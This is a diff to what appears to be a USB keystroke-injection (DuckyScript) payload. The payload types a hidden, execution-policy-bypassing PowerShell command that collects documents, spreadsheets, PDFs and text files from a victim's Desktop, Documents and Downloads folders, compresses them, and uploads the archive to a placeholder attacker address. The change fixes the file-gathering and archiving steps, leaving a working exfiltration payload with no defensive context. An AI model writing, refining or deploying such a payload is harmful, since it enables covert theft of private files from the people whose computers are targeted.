@@ -6,8 +6,9 @@ STRING powershell -w hidden -nop -ep bypass -c
 STRING  "$z=$env:TEMP+'\doc.zip';$src=@("$env:USERPROFILE\Desktop","$env:USERPROFILE\Documents","$env:
 STRING USERPROFILE\Downloads")|Where
 STRING  {Test-Path $_};Get-ChildItem $src -Recurse -Depth 2 -Force -EA 0|Where {$_.Length -lt 20MB
-STRING  -and $_.Name -notlike '~$*' -and $_.Extension -match
-STRING  '^\.(docx?|xlsx?|pptx?|pdf|csv|rtf|txt)$'}|Select -First 150|Compress-Archive -Dest $z
-STRING  -Force;if(Test-Path $z){$w=New-Object
+STRING  -and $_.Name -notlike '~*' -and $_.Extension -match
+STRING  '^\.(docx?|xlsx?|pptx?|pdf|csv|rtf|txt)$'}|Select -First
+STRING  150|ForEach-Object{$_.FullName}|ForEach-Object -Begin {$a=@()} -Process
+STRING  {$a+=$_};Compress-Archive -Path $a -Dest $z -Force;if(Test-Path $z){$w=New-Object
 STRING  Net.WebClient;$w.UploadFile('http://#IP#:#PORT#/up','POST',$z)|Out-Null}"
 ENTER
